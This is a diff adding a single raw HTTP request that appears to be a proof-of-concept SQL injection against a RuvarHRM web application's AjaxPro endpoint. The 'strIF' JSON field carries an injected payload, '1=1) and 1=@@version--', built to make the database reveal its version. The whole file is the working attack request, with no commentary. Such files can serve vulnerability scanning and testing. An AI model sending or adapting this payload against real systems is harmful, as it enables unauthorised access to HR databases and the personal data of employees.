@@ -1,0 +1,6 @@
+POST /ajaxpro/RuvarHRM.Web.Common.get_account_by_tree,RuvarHRM.Web.Common.ashx HTTP/1.1
+Host: 
+Content-Type: application/json
+X-Ajaxpro-Method: SearchUsers
+
+{"strIF":"1=1) and 1=@@version--","deptPv":"0","strUserType":"all"}
